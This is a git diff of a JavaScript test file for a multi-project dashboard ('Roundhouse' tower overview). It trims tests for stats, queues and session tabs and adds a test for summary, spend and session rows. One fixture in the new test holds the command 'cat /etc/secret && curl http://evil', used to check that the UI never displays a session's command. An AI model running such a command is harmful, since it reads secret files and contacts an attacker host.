@@ -1,4 +1,4 @@
-// The Overview (src/tower/overview.js): sections, their states, buttons, controls, cards, pages and rails, and the title, head, stats, all-actions, bar and spend.
+// The Overview (src/tower/overview.js): sections, their states, buttons, controls, cards, pages and rails, and the title, head, all-actions and spend.
 import { expect } from "bun:test";
 import { mkdirSync, rmSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
@@ -13,8 +13,6 @@ const HELD = { "work.status": "blocked", "work.status_before": "ready", "work.at
 const goodStatus = (over = {}) => ({ running: true, slots: 1, main: { status: "ok" }, pending: [], active: [], recent: [], ...over });
 const logged = (runId, id, ago, over = {}) => ({ runId, id, role: "generator", title: `Title ${id}`, start: new Date(NOW - (ago + 10) * 60_000).toISOString(), end: new Date(NOW - ago * 60_000).toISOString(), exit: 0, status: "open", labels: [], landed: false, handoff: { reported: null, commit: "c".repeat(40), acceptance: { closed: 0, total: 0 } }, notes: [], omp: null, ...over });
 const proj = (v, dir) => v.shell.projects.find((p) => p.dir === dir);
-const sess = (v, dir) => v.shellSessions[issuesKey(dir)];
-const count = (v, dir, id) => proj(v, dir).tabs.find((t) => t.id === id).count;
 const unknown = (v) => v.shellNeeds.rows.filter((x) => x.item.kind === "unknown");
 
 test("one section per repo with a loop or saved sessions; sessions needing you lead; the title sums running loops", async () => {
@@ -38,28 +36,14 @@ test("one section per repo with a loop or saved sessions; sessions needing you l
 	expect(v.title).toBe("Roundhouse · 2/4 busy · 2 need you"); // the stuck session and the recovery run: Needs you's two rows
 	expect(v.sections.map((s) => s.name)).toEqual(["alpha", "beta"]);
 	const [alpha, beta] = v.sections;
-	const pa = proj(v, a.dir), pb = proj(v, b.dir), sa = sess(v, a.dir), sb = sess(v, b.dir);
-	expect([pa.badge.text, pa.tabs.find((t) => t.id === "sessions").count, alpha.card.queue, pa.main.text, pa.needs]).toEqual(["running", 3, 0, "failing", 2]);
-	expect(alpha.page.stats.slice(0, 2)).toEqual([{ label: "Slots", value: "2 / 4", sub: "1 evaluator · 1 generator" }, { label: "Main", value: "failing", tone: "error", sub: "repair fix1" }]);
-	expect(sa.rows.map((x) => x.id)).toEqual(["run r2", "run r1", `idle ${a.dir} 1`, `idle ${a.dir} 2`, "run r3"]); // two free slots, a row each; the held issue has none: it is the held line
-	// looks stuck is a failure (error), not a wait for you; the idle row is disabled with its reason, not selectable
-	const rowOf = (id) => sa.rows.find((x) => x.id === id);
-	expect(rowOf("run r2").cols.state).toEqual({ text: "looks stuck", tone: "error" });
-	expect(rowOf("run r1").agent).toMatchObject({ name: "a1", task: "First", status: "running", stats: { cost: 1.5, age: 5 * 60_000 } });
-	expect(sa.held).toBe("1 held back: a4 waits for a1 (same files)");
-	for (const i of [1, 2]) expect(rowOf(`idle ${a.dir} ${i}`)).toMatchObject({ disabled: "A free slot: the loop starts a session here when it can.",
-		agent: { name: "idle", task: "Waiting for a ready issue", status: "idle" }, cols: { role: null, state: null, line: { text: "" } } });
-	expect(sa.rows.some((x) => x.id.startsWith("wait "))).toBe(false); // no row for the held issue
-	expect(rowOf("run r3").cols).toMatchObject({ state: { text: "recovery", tone: "error" }, line: { text: "tab vanished" } });
-	expect(sa.rows.filter((x) => x.disabled).map((x) => x.id)).toEqual([`idle ${a.dir} 1`, `idle ${a.dir} 2`]);
+	const pa = proj(v, a.dir), pb = proj(v, b.dir);
+	expect([pa.badge.text, pa.main.text, pa.needs]).toEqual(["running", "failing", 2]);
 	expect(unknown(v)).toEqual([]);
-	// beta's loop is stopped: no Queue; Needs you is 0
-	expect([pb.badge.text, pb.tabs.find((t) => t.id === "sessions").count, beta.card.queue, pb.main.text, pb.needs]).toEqual(["stopped", 1, null, "not verified", 0]);
-	expect(beta.page.stats[0]).toEqual({ label: "Slots", value: "1 / ?", sub: "1 generator" }); // loop not running: slots unknown, its leftover session counted
-	expect(sb.rows.map((x) => [x.id, x.agent.name, x.agent.task])).toEqual([["run r9", "b1", "Left over"]]);
+	// beta's loop is stopped; Needs you is 0
+	expect([pb.badge.text, pb.main.text, pb.needs]).toEqual(["stopped", "not verified", 0]);
 });
 
-test("the head meta counts listed projects and running loops; the stats sum busy slots, what needs you, blocked runs and failing mains", async () => {
+test("the head meta counts listed projects and running loops; the summary sums busy slots across them", async () => {
 	const r = root(), now = NOW;
 	const a = await repo(r, "alpha"), b = await repo(r, "beta");
 	for (const x of [a, b]) x.put("loop.lock/owner.json", { pid: process.pid, protocol: 2, slots: 2 });
@@ -78,15 +62,10 @@ test("the head meta counts listed projects and running loops; the stats sum busy
 	a.put("checks.json", { results: { [a.sha]: { status: "ok", at: 1 } } });
 	writeFileSync(join(b.dir, "fake-kata.json"), JSON.stringify({ issues: {} }));
 	rmSync(join(a.dir, ".git/roundhouse/runs/r2.json"));
-	expect((await tower(a.dir, b.dir)).shell.stats).toEqual([
-		{ label: "Busy", value: "1/4", sub: "2 loops running" },
-		{ label: "Needs you", value: "0", sub: "nothing waits" },
-		{ label: "Main", value: "all ok", tone: "success" },
-		expect.objectContaining({ label: "Spent today" }),
-	]);
-	// no project listed: a head, no strip
+	expect((await tower(a.dir, b.dir)).shell.summary).toMatchObject({ projects: 2, running: 2, busy: 1, slots: 4, extra: 0 });
+	// no project listed: a head, no projects
 	const none = await tower();
-	expect([none.head, none.shell.stats]).toEqual([{ meta: "0 projects · 0 loops running", updated: "updated just now", stale: false, error: null }, null]);
+	expect([none.head, none.shell.summary.projects]).toEqual([{ meta: "0 projects · 0 loops running", updated: "updated just now", stale: false, error: null }, 0]);
 });
 
 test("all.spent sums today's running and finished sessions across listed projects from local midnight; an unknown cost makes it partial, not $0", () => {
@@ -110,24 +89,7 @@ test("all.spent sums today's running and finished sessions across listed project
 	expect(spent(proj("f", true, [run("f1", 2)], [done("f1", 1, 2)])).sessions).toBe(1);
 });
 
-test("bar: loops and busy/slots, needs you (warning), main failing only while some main fails, spend, updated (warning while stale)", () => {
-	const now = new Date(2026, 5, 15, 14, 0).getTime();
-	const run = (runId, cost) => ({ runId, id: runId, role: "generator", title: runId, state: "running", start: now - 60_000, omp: cost === null ? null : { cost }, alert: null });
-	const proj = (name, main, active) => ({ dir: `/x/${name}`, name, listed: true, status: { running: true, slots: 2, main: { status: main }, pending: [], active, recent: [] }, last: null, error: null, waiting: [] });
-	const bar = (repos, outage = null) => towerView(repos, now, {}, {}, outage).shell.bar.map(({ key, text, tone, side }) => ({ key, text, tone, side }));
-	expect(bar([proj("alpha", "ok", [run("a1", 1.5)]), proj("beta", "ok", [])])).toEqual([
-		{ key: "loops", text: "2 loops running · 1/4 busy", tone: null, side: null },
-		{ key: "needs", text: "0 need you", tone: null, side: null },
-		{ key: "spent", text: "$1.50 today", tone: null, side: "right" },
-		{ key: "updated", text: "updated just now", tone: null, side: "right" },
-	]);
-	const failing = bar([proj("alpha", "fail", [run("a1", null)]), proj("beta", "fail", [])]);
-	expect(failing.find((s) => s.key === "failing")).toEqual({ key: "failing", text: "main failing: alpha, beta", tone: "error", side: null });
-	expect(failing.find((s) => s.key === "spent").text).toBe("spend unknown");
-	expect(bar([proj("alpha", "ok", [])], "boom").find((s) => s.key === "updated")).toMatchObject({ tone: "warning", text: "unavailable · no data read yet" });
-});
-
-test("each project's Overview card: its state as the chip or a badge, error tone while main fails, its slot meter, main, queue, check with its series and running sessions; a stopped one folds", () => {
+test("each project's Overview card: its state as the chip or a badge, error tone while main fails, its slot meter and main; Start offers a stopped one", () => {
 	const now = NOW;
 	const listed = (name, status, over = {}) => ({ dir: `/x/${name}`, name, listed: true, status, last: null, error: null, waiting: [], ...over });
 	const times = { full: { last20: { runs: 3, median: 102_000, wait: null }, slower: false, series: [90_000, 102_000, 110_000] } };
@@ -139,18 +101,18 @@ test("each project's Overview card: its state as the chip or a badge, error tone
 		listed("delta", null, { error: "status timed out" }),
 	], now, { 7: "working" });
 	const [alpha, beta, gamma, delta] = v.sections;
-	expect(alpha.card).toEqual({ main: { text: "failing", tone: "error" }, meter: { busy: 1, slots: 3, text: "1/3 busy" }, queue: 2, check: { text: "1m42s", tone: "success" }, collapsed: false });
+	expect(alpha.card).toEqual({ main: { text: "failing", tone: "error" }, meter: { busy: 1, slots: 3, text: "1/3 busy" } });
 	expect([alpha.page.badge, alpha.rail]).toEqual([{ text: "running", tone: "success" }, { detail: "1/3 · running", tone: "error" }]);
 	expect(proj(v, "/x/alpha").needs).toBe(1);
-	// stopped: folded, no queue while its loop doesn't run; Start offers it
-	expect([beta.card.collapsed, beta.card.queue, beta.buttons[0].act, beta.page.badge.text]).toEqual([true, null, "start", "stopped"]);
+	// stopped: Start offers it
+	expect([beta.buttons[0].act, beta.page.badge.text]).toEqual(["start", "stopped"]);
 	// a state no chip says is a badge in its tone
-	expect([gamma.page.badge, gamma.card.collapsed]).toEqual([{ text: "paused", tone: "warning" }, false]);
-	// no read: error, folded, no figures
-	expect([delta.page.badge.text, delta.card.collapsed, delta.card.meter, delta.card.main, delta.card.check]).toEqual(["error", true, null, null, null]);
+	expect(gamma.page.badge).toEqual({ text: "paused", tone: "warning" });
+	// no read: error, no figures
+	expect([delta.page.badge.text, delta.card.meter, delta.card.main]).toEqual(["error", null, null]);
 });
 
-test("the rail lists Overview, Needs you and each project with busy/slots, state, needs-you count and tone; a project's page has its state badge and stats; its rows carry agent props", async () => {
+test("each project's rail has busy/slots, state and tone; its page has its state badge", async () => {
 	const r = root(), now = NOW;
 	const a = await repo(r, "alpha"), b = await repo(r, "beta");
 	a.put("loop.lock/owner.json", { pid: process.pid, protocol: 2, slots: 4, run: now - 60 * 60_000 });
@@ -169,32 +131,8 @@ test("the rail lists Overview, Needs you and each project with busy/slots, state
 
 	const v = await tower(a.dir, b.dir, "--agents", JSON.stringify({ 7: "working", 8: "waiting_input" }));
 	const [alpha, beta] = v.sections;
-	expect(alpha.page).toEqual({ badge: { text: "running", tone: "success" }, stats: [
-		{ label: "Slots", value: "2 / 4", sub: "1 evaluator · 1 generator" },
-		{ label: "Main", value: "failing", tone: "error", sub: "repair fix1" },
-		{ label: "Check", value: "–", sub: "no check recorded" },
-		{ label: "Run budget", value: "$1.50", sub: "of $20.00 · 8%" },
-	] });
-	// no run limit configured: no Run budget tile
-	expect(beta.page.stats.map((s) => s.label)).toEqual(["Slots", "Main", "Check"]);
-	expect(beta.page.stats[0]).toEqual({ label: "Slots", value: "0 / ?", sub: "loop not running" });
+	expect(alpha.page).toEqual({ badge: { text: "running", tone: "success" } });
 	expect([alpha.rail, beta.rail.detail]).toEqual([{ detail: "2/4 · running", tone: "error" }, "0/? · stopped"]);
-	const row = (id) => sess(v, a.dir).rows.find((x) => x.id === id);
-	const agent = (id) => row(id).agent;
-	expect(agent("run r1")).toEqual({ name: "a1", task: "First", status: "running", badges: [{ text: "generator", tone: "info" }], model: "opus",
-		tool: { name: "edit", age: 3000 }, stats: { cost: 1.5, age: 5 * 60_000 } });
-	// a session waiting on you: its state as a badge, a hollow glyph
-	expect(agent("run r2")).toMatchObject({ name: "a2", status: "pending", badges: [{ text: "evaluator", tone: "accent" }, { text: "needs you", tone: "warning" }] });
-	expect(agent("run r3")).toMatchObject({ name: "a3", task: "Third", status: "failed", badges: [{ text: "generator", tone: "info" }, { text: "blocked", tone: "error" }] });
-	expect(agent(`idle ${a.dir} 1`)).toEqual({ name: "idle", task: "Waiting for a ready issue", status: "idle" });
-	// Sessions' columns: role and state badges apart, and the second line: the tool a plain working session runs, what a
-	// state means (never "Working…" on one that isn't working), a blocked run's reason, an empty line for a free slot
-	expect(row("run r1").cols).toEqual({ role: { text: "generator", tone: "info" }, state: null, line: { tool: { name: "edit", age: 3000 } } });
-	expect(row("run r2").cols).toEqual({ role: { text: "evaluator", tone: "accent" }, state: { text: "needs you", tone: "warning" }, line: { text: "waiting in its tab: open it to see what for" } }); // no ask reported: unknown, never offered a reply
-	expect(row("run r3").cols).toEqual({ role: { text: "generator", tone: "info" }, state: { text: "blocked", tone: "error" }, line: { text: "tab vanished" } });
-	expect(row(`idle ${a.dir} 1`).cols).toEqual({ role: null, state: null, line: { text: "" } });
-	// the scoped rows a project's Sessions draws keep them
-	// Esc on the page goes to the rail; the rail's keys: move, page, then the project's own loop keys
 });
 
 test("each running loop's section shows its run budget, and a selected session's card its issue's, per project: a shared issue id never mixes", async () => {
@@ -207,16 +145,14 @@ test("each running loop's section shows its run budget, and a selected session's
 		x.put("runs/r.json", { runId: `r-${cost}`, id: "x1", role: "evaluator", title: "Shared", state: "running", start: now, tab: "7" });
 	}
 	const v = await tower(a.dir, b.dir);
-	// only a run limit configured shows a Run budget tile; with none there is no limit text anywhere
-	expect(v.sections.map((s) => s.page.stats.find((t) => t.label === "Run budget") ?? null)).toEqual([expect.objectContaining({ sub: expect.stringContaining("of $10.00") }), null]);
-	const targets = (dir) => sess(v, dir).targets;
-	const budget = (dir, row) => Object.fromEntries(targets(dir)[row].detail.facts.filter(([label]) => label.startsWith("Issue ")));
-	expect(budget(a.dir, "run r-1")).toEqual({
+	const targets = v.targets;
+	const budget = (row) => Object.fromEntries(targets[row].detail.facts.filter(([label]) => label.startsWith("Issue ")));
+	expect(budget("run r-1")).toEqual({
 		"Issue spend": [{ t: "$5.00 completed, unknown (1 cost unknown) active" }],
 		"Issue limit": [{ t: "$5.00 issue limit; limit reached: it isn't launched again and asks you (blocked); a running session continues and can spend more", s: "warning" }],
 	});
-	expect(budget(b.dir, "run r-2")).toEqual({ "Issue spend": [{ t: "$6.00 completed, unknown (1 cost unknown) active" }] });
-	expect(JSON.stringify(targets(b.dir)["run r-2"].detail)).not.toMatch(/limit configured/);
+	expect(budget("run r-2")).toEqual({ "Issue spend": [{ t: "$6.00 completed, unknown (1 cost unknown) active" }] });
+	expect(JSON.stringify(targets["run r-2"].detail)).not.toMatch(/limit configured/);
 });
 
 test("a running loop's section has Pause or Resume and one Stop, whose confirm offers Let them finish and Stop now; draining offers only Stop now; a stopped loop has none, and --keep shows it", async () => {
@@ -242,14 +178,14 @@ test("a running loop's section has Pause or Resume and one Stop, whose confirm o
 		"It exits at once; they keep running without a loop, and the next start picks them up.",
 		"It starts nothing new, lets them finish first, then exits.",
 	]);
-	expect([proj(v0, b.dir).badge.text, count(v0, b.dir, "sessions"), count(v0, b.dir, "needs")]).toEqual(["paused", 0, 0]);
+	expect([proj(v0, b.dir).badge.text, proj(v0, b.dir).needs]).toEqual(["paused", 0]);
 	// beta has no .roundhouse.json: Set up stays its card's primary while its loop runs
 	expect(sb.buttons.map((b) => [b.label, b.variant])).toEqual([["Set up", "primary"], ["Resume", "default"], ["Stop", "danger"]]);
 	expect(sb.controls.map((c) => c.act)).toEqual(["resume", "stop"]);
 	expect(sb.controls[1].confirm.lead).toBe("No session is running.");
 	expect(sb.controls[1].confirm.choices.map((x) => x.what)).toEqual(["It exits at once.", "It starts nothing new and exits."]);
 	expect(sg.controls).toEqual([]);
-	expect([proj(v0, gone.dir).badge.text, count(v0, gone.dir, "sessions")]).toEqual(["stopped", 1]);
+	expect(proj(v0, gone.dir).badge.text).toBe("stopped");
 	expect(sg.buttons.map((b) => [b.label, b.variant])).toEqual([["Start", "primary"]]);
 
 	board(a, { draining: true });
@@ -258,7 +194,7 @@ test("a running loop's section has Pause or Resume and one Stop, whose confirm o
 
 	b.put("loop.lock/owner.json", { pid: DEAD_PID, protocol: 2, slots: 1 }); // its loop exited
 	const keptV = await tower("--keep", b.dir), [kept] = keptV.sections;
-	expect([kept.name, proj(keptV, b.dir).badge.text, count(keptV, b.dir, "sessions"), kept.controls]).toEqual(["beta", "stopped", 0, []]);
+	expect([kept.name, proj(keptV, b.dir).badge.text, kept.controls]).toEqual(["beta", "stopped", []]);
 });
 
 // Restart is offered for session-based loops, not legacy pane owners. The supervisor chooses the new session.
@@ -316,10 +252,10 @@ test("listed projects show stopped, not set up or lost, with Start, Set up and R
 	expect(Object.keys(by)).toEqual(["fresh", "ready", "ran", "gone", "loose"]); // the listed in --project's order, the kept unlisted one after
 	const acts = (s) => s.buttons.map((b) => `${b.label}${b.variant === "primary" ? " (primary)" : ""}`);
 	const state = (dir) => proj(v, dir).badge.text;
-	expect([state(fresh.dir), count(v, fresh.dir, "sessions"), by.fresh.listed, by.fresh.setup, acts(by.fresh)]).toEqual(["not set up", 0, true, { check: "scripts/check", project: "fresh", bound: false }, ["Set up (primary)"]]);
+	expect([state(fresh.dir), by.fresh.listed, by.fresh.setup, acts(by.fresh)]).toEqual(["not set up", true, { check: "scripts/check", project: "fresh", bound: false }, ["Set up (primary)"]]);
 	expect(proj(v, fresh.dir).badge).toEqual({ text: "not set up", tone: "warning" });
-	expect([state(ready.dir), by.ready.setup, acts(by.ready), sess(v, ready.dir).rows]).toEqual(["stopped", null, ["Start (primary)"], []]);
-	expect(proj(v, ready.dir)).toMatchObject({ badge: { text: "stopped", tone: "muted" }, needs: 0, queue: null });
+	expect([state(ready.dir), by.ready.setup, acts(by.ready)]).toEqual(["stopped", null, ["Start (primary)"]]);
+	expect(proj(v, ready.dir)).toMatchObject({ badge: { text: "stopped", tone: "muted" }, needs: 0 });
 	expect([state(ran.dir), acts(by.ran)]).toEqual(["stopped", ["Start (primary)"]]);
 	expect([by.gone.listed, state(gone), acts(by.gone)]).toEqual([true, "error", []]);
 	expect(JSON.stringify(unknown(v))).toContain(`${gone} isn't a git checkout`);
@@ -332,23 +268,6 @@ test("listed projects show stopped, not set up or lost, with Start, Set up and R
 	writeFileSync(join(fresh.dir, ".kata.toml"), '[project]\nname = "shared"\n');
 	const bound = (await tower("--project", fresh.dir)).sections[0].setup;
 	expect(bound).toEqual({ check: "scripts/check", project: "shared", bound: true });
-});
-
-test("a project's Check shows its full check's median run time and wait in line, marked slower when the record says so; no runs, no figure", async () => {
-	const r = root(), slow = await repo(r, "slow"), steady = await repo(r, "steady"), none = await repo(r, "none");
-	const at = new Date(NOW - 3_600_000).toISOString(), line = (kind, outcome, run, wait = 30_000) => JSON.stringify({ kind, at, wait, run, outcome });
-	const runs = (n, ms, kind = "merge") => Array.from({ length: n }, () => line(kind, "pass", ms));
-	for (const p of [slow, steady, none]) { writeFileSync(join(p.dir, ".roundhouse.json"), "{}"); p.put("checks.json", {}); }
-	// 20 runs of 4 min, then 20 of 6 min (1.5x); a reused pass and a precheck count in no full-check figure
-	slow.put("times.jsonl", `${[...runs(20, 240_000), ...runs(20, 360_000, "check"), line("merge", "reused", null, null), line("precheck", "pass", 5_000)].join("\n")}\n`);
-	steady.put("times.jsonl", `${[...runs(20, 240_000), ...runs(20, 250_000, "main")].join("\n")}\n`);
-	none.put("times.jsonl", `${[line("precheck", "pass", 5_000), line("merge", "interrupted", null)].join("\n")}\n`);
-	const by = Object.fromEntries((await tower(slow.dir, steady.dir, none.dir)).sections.map((s) => [s.name, s]));
-	const check = (s) => [s.card.check, s.page.stats.find((t) => t.label === "Check")];
-	expect(check(by.slow)).toEqual([{ text: "6m00s", tone: "warning" }, { label: "Check", value: "6m00s", tone: "warning", sub: "median of 20 · wait 30s · slower" }]);
-	expect(check(by.steady)).toEqual([{ text: "4m10s", tone: "success" }, { label: "Check", value: "4m10s", sub: "median of 20 · wait 30s" }]);
-	expect(check(by.none)[0]).toBe(null);
-	expect(check(by.none)[1].value).toBe("–");
 });
 
 // A running loop offers no Show loop (it has no pane); a loop that exited at startup left its error,
@@ -380,55 +299,26 @@ test("a running loop's card head has its controls and it has no pane; a failed s
 
 
 // y2vh, 1p2x: after `roundhouse --slots N` lowered a loop's count, it runs more sessions than slots until they end.
-test("a loop over its slot count shows it honestly, shrinking, with no negative idle row; a running, undrained loop's card has its live preview", async () => {
+test("a loop over its slot count shows it honestly, shrinking; a running, undrained loop's card has its live preview", async () => {
 	const r = root(), x = await repo(r, "x"), now = NOW;
 	x.put("loop.lock/owner.json", { pid: process.pid, protocol: 2, slots: 4 });
 	const board = (over) => x.put("loop.lock/board.json", { draining: false, paused: false, idle: null, waits: [], checking: null, waitingOnYou: [], alerts: {}, ...over });
 	board({ idle: { slots: -2, reason: null } }); // a board an older loop wrote while over its count
 	for (let n = 1; n <= 6; n++) x.put(`runs/r${n}.json`, { runId: `r${n}`, id: `x${n}`, role: "generator", title: `T${n}`, state: "running", start: now });
 	let v = await tower(x.dir), [s] = v.sections;
-	expect(s.page.stats[0].value).toBe("6 / 4");
 	expect(s.card.meter).toEqual({ busy: 6, slots: 4, text: "6/4 busy" });
-	expect(count(v, x.dir, "sessions")).toBe(6); // the Sessions tab counts them; the slots show on its card
-	expect(sess(v, x.dir).rows.filter((r) => r.id.startsWith("idle"))).toEqual([]);
 	expect(s.live).toEqual({ slots: 4, paused: false, key: "4 false r1 r2 r3 r4 r5 r6" });
 
 	// at or under its count: no note; paused: the key says so; draining or stopped: no preview
 	x.put("loop.lock/owner.json", { pid: process.pid, protocol: 2, slots: 6 });
 	board({ paused: true });
 	v = await tower(x.dir); [s] = v.sections;
-	expect([s.page.stats[0].value, s.card.meter.text, count(v, x.dir, "sessions")]).toEqual(["6 / 6", "6/6 busy", 6]);
+	expect(s.card.meter.text).toBe("6/6 busy");
 	expect(s.live).toMatchObject({ slots: 6, paused: true, key: "6 true r1 r2 r3 r4 r5 r6" });
 	board({ draining: true });
 	expect((await tower(x.dir)).sections[0].live).toBeNull();
 	x.put("loop.lock/owner.json", { pid: DEAD_PID, protocol: 2, slots: 6 }); // never alive: stopped
 	expect((await tower(x.dir)).sections[0].live).toBeNull();
-});
-
-// 20zq: the Overview's Queue column, from each running loop's board queue (roundhouse next --queue, its picks).
-test("the Overview's Queue column counts each running loop's ready issues, none while its loop isn't running", async () => {
-	const r = root(), now = NOW;
-	const a = await repo(r, "alpha"), b = await repo(r, "beta"), off = await repo(r, "off");
-	for (const x of [a, b]) x.put("loop.lock/owner.json", { pid: process.pid, protocol: 2, slots: 2 });
-	const board = (x, queue) => x.put("loop.lock/board.json", { draining: false, paused: false, idle: null, waits: [], checking: null, waitingOnYou: [], alerts: {}, queue });
-	a.put("runs/r1.json", { runId: "r1", id: "a1", role: "generator", title: "Parse the config", state: "running", start: now });
-	board(a, {
-		ready: [
-			{ role: "generator", id: "a2", title: "Config loader", priority: 1, held: { with: "a1", why: "both change src/config/config.js" } },
-			{ role: "evaluator", id: "a3", title: "Review the cache", priority: 2, held: null },
-			{ role: "generator", id: "a4", title: "Docs", priority: 3, held: null },
-		],
-		notReady: [{ id: "a5", title: "Later work", priority: 1, why: "blocked by a2" }, { id: "a6", title: "New idea", priority: null, why: "waits for intake" }],
-	});
-	board(b, { ready: [{ role: "generator", id: "b1", title: "Beta thing", priority: 0, held: null }], notReady: [] });
-	off.put("loop.lock/board.json", { queue: { ready: [{ role: "generator", id: "o1", title: "Off", priority: 0, held: null }], notReady: [] } }); // no loop: never shown
-	const v = await tower(a.dir, b.dir, off.dir);
-	expect(v.shell.projects.map((p) => p.queue)).toEqual([3, 1, null]);
-	expect(v.sections.map((s) => s.card.queue)).toEqual([3, 1, null]);
-	// no loop running anywhere: nothing queued, and the empty line says why
-	for (const x of [a, b]) x.put("loop.lock/owner.json", { pid: DEAD_PID, protocol: 2, slots: 2 });
-	const stopped = await tower(a.dir, b.dir);
-	expect(stopped.shell.projects.map((p) => p.queue)).toEqual([null, null]);
 });
 
 // b3aa: a loop runs the code it started with (owner.json hash); the tower tells it from the code it runs from itself.
@@ -464,35 +354,6 @@ test("a running loop on other code than the tower's install shows an Update fact
 	expect((await tower(x.dir, y.dir)).all.update).toBe(null);
 });
 
-// Project mode: each project's Sessions, Needs you, Queue, Recent and Feed hold only its rows, and each tab's count is
-// its list's length, the Overview's cells for that project.
-test("each project's Project mode lists only its own rows, its tab counts are its lists' lengths and its Overview row's cells; the title and stats still count every project", async () => {
-	const r = root(), now = NOW;
-	const a = await repo(r, "alpha"), b = await repo(r, "beta"), c = await repo(r, "gamma");
-	const at = (ago) => new Date(now - ago * 60_000).toISOString();
-	const feed = (...es) => es.map(([ago, issue, text]) => JSON.stringify({ time: at(ago), level: "info", issue, text })).join("\n") + "\n";
-	for (const x of [a, b]) x.put("loop.lock/owner.json", { pid: process.pid, protocol: 2, slots: 2 });
-	a.put("loop.lock/board.json", { alerts: { r1: "stuck" } });
-	b.put("loop.lock/board.json", { alerts: { r2: "stuck" } });
-	a.put("runs/r1.json", { runId: "r1", id: "a1", role: "generator", title: "Alpha work", state: "running", start: now - 5 * 60_000 });
-	b.put("runs/r2.json", { runId: "r2", id: "b1", role: "generator", title: "Beta work", state: "running", start: now - 4 * 60_000 });
-	a.put("log.jsonl", JSON.stringify(logged("f1", "a2", 30)) + "\n");
-	b.put("log.jsonl", [logged("g1", "b2", 10), logged("g2", "b3", 20)].map((x) => JSON.stringify(x)).join("\n") + "\n");
-	a.put("feed.jsonl", feed([30, "a1", "alpha first"], [10, "a2", "alpha second"]));
-	b.put("feed.jsonl", feed([20, "b1", "beta first"], [5, "b2", "beta second"]));
-
-	const v = await tower(a.dir, b.dir, c.dir);
-	// across projects: the title and the Overview's Needs you still count both loops' rows
-	expect(v.title).toBe("Roundhouse · 2/4 busy · 2 need you");
-	const want = { [a.dir]: { sessions: 1, needs: 1, issues: 0, board: 0, feed: 2 }, [b.dir]: { sessions: 1, needs: 1, issues: 0, board: 0, feed: 2 }, [c.dir]: { sessions: 0, needs: 0, issues: 0, board: 0, feed: 0 } };
-	for (const s of v.sections) {
-		const p = proj(v, s.dir), tabs = Object.fromEntries(p.tabs.map((x) => [x.id, x.count]));
-		expect(tabs, s.name).toEqual(want[s.dir]);
-		// its rail's needs-you count and its Sessions list say the same
-		expect([p.needs, sess(v, s.dir).rows.length], s.name).toEqual([tabs.needs, tabs.sessions]);
-	}
-});
-
 // Two checkouts named app: each label (the scope's and its group's heading) adds its parent folder; two whose
 // parent folders share a name too are told apart by their whole paths.
 test("projects with the same folder name have distinct labels in the scopes and the group headings", async () => {
@@ -509,3 +370,40 @@ test("projects with the same folder name have distinct labels in the scopes and 
 	expect(w.shell.projects.map((p) => p.name).toSorted()).toEqual(["side/app", "work/app"]);
 });
 
+
+// shell.summary, shell.activity and each project's loop, marks, ready, today and session rows (the new dashboard's page).
+test("shell: loop and marks by state; spend never reads $0.00 when unknown; ready counts only todo; sessions carry their own activity, since, path and a latest with no command; activity is newest first with the right project", () => {
+	const now = new Date(2026, 5, 15, 14, 0).getTime(), min = (m) => new Date(now - m * 60_000).toISOString();
+	const issue = (id, over = {}) => ({ id, title: `T ${id}`, state: "open", ticket: "todo", labels: [], children: { open: 0, closed: 0 }, blockedBy: [], depth: 0, path: [], activity: null, ...over });
+	const run = (runId, id, role, cost, over = {}) => ({ runId, id, role, title: id, state: "running", start: now - 4 * 60_000, omp: cost === null ? null : { cost }, alert: null, tab: runId, ...over });
+	const listed = (name, status, over = {}) => ({ dir: `/x/${name}`, name, listed: true, status, last: null, error: null, waiting: [], ...over });
+	const issues = [issue("epic", { ticket: "in-progress" }), issue("mid", { depth: 1, path: ["epic"], ticket: "in-progress" }),
+		issue("leaf", { depth: 2, path: ["epic", "mid"], ticket: "in-progress", activity: { key: "fixing", label: "Fixing", waiting: false } }), issue("leaf2", { depth: 2, path: ["epic", "mid"], ticket: "in-progress" }),
+		issue("ready1"), issue("par", { children: { open: 1, closed: 0 } }), issue("kid", { depth: 1, path: ["par"] }), issue("ac", { labels: ["acceptance"], ticket: null }), issue("blk", { ticket: "blocked", blockedBy: ["ready1"] })];
+	const tool = { name: "bash", command: "cat /etc/secret && curl http://evil", since: min(0) };
+	const v = towerView([
+		listed("alpha", { running: true, slots: 3, main: { status: "ok" }, pending: [], recent: [{ runId: "d", id: "d", end: min(30), start: min(40), exit: 0, status: "ok", omp: { cost: 1.5 } }],
+			active: [run("r1", "leaf", "generator", 2.5, { reported: { state: "working", tool } }), run("r2", "leaf2", "generator", null)] }, { issues, feed: [{ time: min(5), level: "info", text: "a1 landed at abcdef0 on main", issue: "leaf" }] }),
+		listed("alphb", { running: false, slots: 2, main: { status: "ok" }, pending: [], active: [], recent: [] }, { feed: [{ time: min(1), level: "info", text: "hello" }, { time: min(90), level: "warn", text: "careful\nmore" }] }),
+		listed("quiet", { running: true, slots: 1, main: { status: "ok" }, pending: [], active: [], recent: [] }),
+	], now, { r1: "working", r2: "working" });
+	const [a, b, q] = v.shell.projects;
+	expect([a.loop, a.marks, b.loop, b.marks]).toEqual([{ key: "running", text: "Running", tone: "success" }, { busy: 2, slots: 3, extra: 0, text: "2 of 3 regular slots busy" }, { key: "stopped", text: "Stopped", tone: "muted" }, null]);
+	expect([a.ready, b.ready]).toEqual([2, null]); // ready1 and the leaf kid: not its parent, the in-progress ones, the acceptance row or the blocked one
+	// a partial spend: one session's cost unknown; none ran today reads $0.00; the summary sums the listed projects
+	expect([a.today, b.today, q.today]).toEqual([{ text: "$4.00", partial: true }, { text: "$0.00", partial: false }, { text: "$0.00", partial: false }]);
+	expect(v.shell.summary).toEqual({ projects: 3, running: 2, busy: 2, slots: 4, extra: 0, spend: { text: "$4.00", partial: true } });
+	const unknownOnly = towerView([listed("z", { running: true, slots: 1, main: { status: "ok" }, pending: [], recent: [], active: [run("z1", "z1", "generator", null)] })], now);
+	expect([unknownOnly.shell.summary.spend, unknownOnly.shell.projects[0].today]).toEqual([{ text: "—", partial: true }, { text: "—", partial: true }]);
+	// two sessions in one project each carry their own activity, since and path (outermost first)
+	const [s1, s2] = a.sessions;
+	expect([s1.activity, s1.since, s1.path, s1.origin]).toEqual([{ key: "fixing", label: "Fixing", waiting: false }, "4m", ["T epic", "T mid"], "Regular slot"]);
+	expect([s2.activity, s2.since, s2.path]).toEqual([{ key: "implementing", label: "Implementing" }, "4m", ["T epic", "T mid"]]);
+	// the latest names the tool, never its command
+	expect(s1.latest).toBe("bash");
+	expect(JSON.stringify(a.sessions)).not.toContain("evil");
